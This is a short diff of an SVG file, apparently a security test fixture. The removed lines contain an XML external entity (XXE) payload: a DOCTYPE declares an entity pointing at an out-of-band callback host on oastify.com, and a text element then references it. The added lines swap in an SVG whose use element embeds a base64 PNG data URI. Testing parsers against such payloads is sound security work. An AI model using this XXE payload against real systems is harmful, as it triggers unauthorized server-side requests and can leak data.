@@ -1,10 +1,4 @@
-<?xml version="1.0" encoding="ISO-8859-1"?>
-<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN"
-  "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd" [
-  <!-- an internal subset can be embedded here -->
-  <!ENTITY xxe SYSTEM "https://hf02co1tacva1hhauad8aqt1us0johc6.oastify.com">
-]>
-<svg width="100%" height="100%" viewBox="0 0 100 100"
-     xmlns="http://www.w3.org/2000/svg">
-  <text x="20" y="35">My &xxe;</text>
+<svg width="200" height="200"
+  xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+  <use xlink:href="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAACAAAAAgCAIAAAD8GO2jAAAACXBIWXMAAA7EAAAOxAGVKw4bAAAAYUlEQVRIiWP88UNBPEhUTUw+PEgxPlRFU1Q8L0gxPjwvSFRNTD4g4L9z++xrrHfW88gLc0jwsl879t1AgZVTNOD7yQcH3klJbayqYhgFo2AUjIJRMApGwSgYBaNgFAwTAADDuRcCImSBTwAAAABJRU5ErkJggg=="/>
 </svg>
